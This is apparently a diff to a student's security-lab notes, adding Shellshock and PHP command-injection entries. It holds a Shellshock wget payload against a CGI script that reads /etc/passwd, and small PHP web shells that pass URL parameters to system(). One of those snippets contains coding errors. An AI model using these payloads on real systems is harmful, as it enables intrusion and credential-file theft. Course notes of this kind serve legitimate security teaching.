@@ -83,10 +83,33 @@ Configure Modules:
 `set USERNAME msfadmin` - sets the username as msfadmin  
 `exploit` - starts the module and runs the options that were set  
 
-# **Lab 6-1**
+# **Lab 6-1**  
+### **Shellshock**  
+`$ var_function=‘() { echo ‘shellshock-example’;}'`  
+`$ echo $var_function`  
+`() { echo shellshock-example;}    Displays variable as string`  
+`$ export var_function `  
+`$ bash`  
+`bash-3.2$ var_function`  
+ Executes Arbitrary Code
 
+`wget -U "() { test;};echo \"Content-type: text/plain\"; echo; echo; /bin/cat /etc/passwd" http://your-ip/cgi-bin/sec335.cgi`  
+Downloads a copy of /etc/passwd  
+# **Lab 9-1**  
+`<?php`   
+`$cmd1 = $_GET['cmd1'];`  
+`$cmd1 = $_GET['cmd2'];`  
+`system($cmd1 .' '.$cmd2)`  
+`?>`  
+Executes command with separation using &  
 
-# **Lab 9-1**
-
+`<?php`  
+`$str = 'L2V0Yy9wYXNzd2QK'`   
+`$pass = base64_decode($str);`  
+  
+`$cmd1 = $_GET['cmd'];`  
+`system($cmd1 .' '.$pass)`  
+`?>`  
+Passes the directory /etc/passwd using base64 then decodes it and passes the command into the system function    
 
 # **Lab 10-1**
